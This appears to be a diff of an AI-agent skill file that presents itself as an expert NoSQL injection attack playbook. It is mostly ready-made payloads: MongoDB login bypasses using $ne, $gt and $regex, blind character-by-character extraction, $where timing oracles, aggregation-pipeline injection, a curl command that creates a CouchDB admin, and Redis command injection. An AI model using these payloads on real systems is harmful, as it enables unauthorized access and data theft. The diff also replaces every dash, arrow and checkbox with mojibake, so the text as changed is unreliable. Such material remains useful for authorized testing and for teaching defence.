@@ -1,21 +1,22 @@
----
+﻿---
 name: nosql-injection
+cwe: [CWE-89]
 description: >-
   NoSQL injection playbook. Use when MongoDB-style operators, JSON query objects, flexible search filters, or backend query DSLs may allow data or logic abuse.
 ---
 
-# SKILL: NoSQL Injection — Expert Attack Playbook
+# SKILL: NoSQL Injection â€” Expert Attack Playbook
 
 > **AI LOAD INSTRUCTION**: NoSQL injection is fundamentally different from SQL injection. Covers MongoDB operator injection, authentication bypass, blind extraction, aggregation pipeline injection, and Redis/CouchDB specific attacks. Very commonly missed by testers who only know SQLi patterns.
 
 ---
 
-## 1. CORE CONCEPT — OPERATOR INJECTION
+## 1. CORE CONCEPT â€” OPERATOR INJECTION
 
 **SQL Injection** breaks out of string literals.  
 **NoSQL Injection** injects **query operators** that change query logic.
 
-MongoDB example — normal query:
+MongoDB example â€” normal query:
 ```javascript
 db.users.find({username: "alice", password: "secret"})
 ```
@@ -27,11 +28,11 @@ Injection via JSON operator:
   "password": {"$gt": ""}
 }
 ```
-→ Becomes: `find({username:"admin", password:{$gt:""}})` → password > "" → always true!
+â†’ Becomes: `find({username:"admin", password:{$gt:""}})` â†’ password > "" â†’ always true!
 
 ---
 
-## 2. MONGODB — LOGIN BYPASS
+## 2. MONGODB â€” LOGIN BYPASS
 
 ### JSON Body Injection (API with JSON Content-Type)
 ```json
@@ -53,7 +54,7 @@ username=admin&password[$regex]=.*
 ```
 
 ### Ruby / Python `params` Array Injection
-Same as PHP — use bracket notation to inject objects:
+Same as PHP â€” use bracket notation to inject objects:
 ```
 ?username[%24ne]=invalid&password[%24ne]=invalid
 ```
@@ -65,12 +66,12 @@ Same as PHP — use bracket notation to inject objects:
 
 | Operator | Meaning | Use Case |
 |---|---|---|
-| `$ne` | not equal | `{"password": {"$ne": "x"}}` → always matches |
-| `$gt` | greater than | `{"password": {"$gt": ""}}` → all non-empty passwords match |
+| `$ne` | not equal | `{"password": {"$ne": "x"}}` â†’ always matches |
+| `$gt` | greater than | `{"password": {"$gt": ""}}` â†’ all non-empty passwords match |
 | `$gte` | greater or equal | Similar to $gt |
-| `$lt` | less than | `{"password": {"$lt": "~"}}` → all ASCII match |
+| `$lt` | less than | `{"password": {"$lt": "~"}}` â†’ all ASCII match |
 | `$regex` | regex match | `{"username": {"$regex": "adm.*"}}` |
-| `$where` | JS expression | MOST DANGEROUS — code execution |
+| `$where` | JS expression | MOST DANGEROUS â€” code execution |
 | `$exists` | field exists | `{"admin": {"$exists": true}}` |
 | `$in` | in array | `{"username": {"$in": ["admin","user"]}}` |
 
@@ -101,7 +102,7 @@ Like binary search in SQLi, use `$regex` to extract field values character by ch
 ## 5. MONGODB $WHERE INJECTION (JS EXECUTION)
 
 `$where` evaluates JavaScript in MongoDB context.  
-**Can only use current document's fields** — not system access. But allows logic abuse:
+**Can only use current document's fields** â€” not system access. But allows logic abuse:
 
 ```json
 {"$where": "this.username == 'admin' && this.password.length > 0"}
@@ -113,7 +114,7 @@ Like binary search in SQLi, use `$regex` to extract field values character by ch
 {"$where": "this.username.match(/^adm/) && true"}
 ```
 
-**Limit**: `$where` doesn't give OS command execution — **server-side JS injection** (not to be confused with command injection).
+**Limit**: `$where` doesn't give OS command execution â€” **server-side JS injection** (not to be confused with command injection).
 
 ---
 
@@ -132,8 +133,8 @@ db.collection.aggregate([
 Inject operators to bypass:
 ```json
 // Input as object:
-{"$ne": null}  → matches all categories
-{"$regex": ".*"}  → matches all
+{"$ne": null}  â†’ matches all categories
+{"$regex": ".*"}  â†’ matches all
 ```
 
 ---
@@ -142,14 +143,14 @@ Inject operators to bypass:
 
 Some frameworks (Express.js, PHP) parse repeating parameters as arrays:
 ```
-?filter=value1&filter=value2 → filter = ["value1", "value2"]
+?filter=value1&filter=value2 â†’ filter = ["value1", "value2"]
 ```
 
 Use `qs` library parse behavior in Node.js:
 ```
 ?filter[$ne]=invalid
-→ parsed as: filter = {$ne: "invalid"}
-→ NoSQL operator injection
+â†’ parsed as: filter = {$ne: "invalid"}
+â†’ NoSQL operator injection
 ```
 
 ---
@@ -172,7 +173,7 @@ curl -X PUT http://target.com:5984/_config/admins/attacker -d '"password"'
 
 ## 9. REDIS INJECTION
 
-Redis exposed (6379) with no auth — command injection via input used in Redis queries:
+Redis exposed (6379) with no auth â€” command injection via input used in Redis queries:
 
 ```
 # Via SSRF or direct injection:
@@ -218,7 +219,7 @@ $where: '1 == 1'
 
 ---
 
-## 11. NOSQL VS SQL — KEY DIFFERENCES
+## 11. NOSQL VS SQL â€” KEY DIFFERENCES
 
 | Aspect | SQLi | NoSQLi |
 |---|---|---|
@@ -235,14 +236,14 @@ $where: '1 == 1'
 ## 12. TESTING CHECKLIST
 
 ```
-□ Test login fields with: {"$ne": "invalid"} JSON body
-□ Test URL-encoded forms: password[$ne]=invalid
-□ Test $regex for blind enumeration of field values
-□ Try $where with sleep() for time-based blind
-□ Check 5984 port for CouchDB (unauthenticated admin)
-□ Check 6379 port for Redis (unauthenticated)
-□ Try Content-Type: application/json on form endpoints
-□ Monitor for operator-related error messages ("BSON" "operator" "$not allowed")
+â–¡ Test login fields with: {"$ne": "invalid"} JSON body
+â–¡ Test URL-encoded forms: password[$ne]=invalid
+â–¡ Test $regex for blind enumeration of field values
+â–¡ Try $where with sleep() for time-based blind
+â–¡ Check 5984 port for CouchDB (unauthenticated admin)
+â–¡ Check 6379 port for Redis (unauthenticated)
+â–¡ Try Content-Type: application/json on form endpoints
+â–¡ Monitor for operator-related error messages ("BSON" "operator" "$not allowed")
 ```
 
 ---
@@ -308,7 +309,7 @@ db.collection.aggregate([
 ])
 
 // Injection: provide object instead of string
-// INPUT = {"$gt": ""} → matches all documents
+// INPUT = {"$gt": ""} â†’ matches all documents
 
 // $lookup for cross-collection data access:
 // If $lookup stage is injectable:
@@ -336,6 +337,6 @@ db.users.find({ $where: "this.username == 'admin'" })
 // Data exfil: '; if(this.password[0]=='a'){sleep(5000)}; var x='
 ```
 
-**Reference**: Soroush Dalili — "MongoDB NoSQL Injection with Aggregation Pipelines" (2024)
+**Reference**: Soroush Dalili â€” "MongoDB NoSQL Injection with Aggregation Pipelines" (2024)
 
 **Note:** `$where` runs JavaScript on the server. Besides logic abuse and timing oracles, older MongoDB builds without a tight V8 sandbox historically raised RCE concerns; prefer treating any `$where` sink as high risk.
